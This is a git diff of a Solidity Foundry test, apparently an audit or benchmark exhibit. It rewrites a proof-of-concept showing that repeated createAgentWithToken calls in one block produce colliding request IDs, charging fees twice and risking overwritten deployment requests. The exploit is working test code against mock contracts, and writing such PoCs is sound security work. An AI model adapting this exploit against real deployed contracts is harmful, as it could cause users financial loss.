@@ -3,48 +3,58 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L15_r1 is ExhibitHarness {
-    function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xCAFE);
-        _victim(victim);
-        _attacker(attacker);
+    address internal constant USER = address(0xB0B);
+    address internal constant ATTACKER = address(0xBAD);
+    string internal constant PROPOSAL = "eyJ0eXBlIjoiREEifQ==";
+    string internal constant URL1 = "https://server1.example";
+    string internal constant URL2 = "https://server2.example";
+
+    function _setup() private {
+        _victim(USER);
+        _attacker(ATTACKER);
         _protocol(address(blueprint));
+
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100);
+
+        mockToken.mint(USER, 1000);
+        vm.prank(USER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function exploit() internal override {
+        _setup();
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        uint256 cost = 100;
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
-
-        mockToken.mint(victim, cost * 10);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        string memory prop = "prop";
-        string memory url1 = "url1";
-        string memory url2 = "url2";
-        uint256 balBefore = mockToken.balanceOf(victim);
-
-        vm.startPrank(victim);
-        bytes32 req1 = blueprint.createAgentWithToken(
-            projectId, prop, address(0), url1, address(mockToken)
+        // First request
+        vm.prank(USER);
+        bytes32 requestID1 = blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), URL1, address(mockToken)
         );
-        blueprint.upgradeProject(projectId);
 
-        (bool ok, ) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "createAgentWithToken(bytes32,string,address,string,address)",
-                projectId,
-                prop,
-                address(0),
-                url2,
-                address(mockToken)
-            )
+        // Second request with same projectId & proposal, different serverURL, same block
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithToken(bytes32,string,address,string,address)",
+            projectId, PROPOSAL, address(0), URL2, address(mockToken)
         );
-        vm.stopPrank();
+        vm.prank(USER);
+        (bool ok2, bytes memory ret2) = address(blueprint).call(data);
+        assertTrue(ok2, "second colliding request reverted; overwrite impossible");
 
-        assertTrue(ok, "second create reverted");
-        assertEq(mockToken.balanceOf(victim), balBefore - 2 * cost, "fees not paid twice");
-        assertTrue(req1 != bytes32(0), "first request missing");
+        bytes32 requestID2 = abi.decode(ret2, (bytes32));
+        assertEq(requestID1, requestID2, "requestIDs did not collide");
+
+        // Worker picks up the request, then deployment owner updates config on the first requestID
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, requestID1);
+
+        vm.prank(USER);
+        blueprint.updateWorkerDeploymentConfig(
+            address(mockToken), projectId, requestID1, "updated-config"
+        );
+
+        // The surviving request must still be distinguishable
+        assertEq(blueprint.getLatestDeploymentRequestID(USER), requestID1, "latest request overwritten");
     }
 }
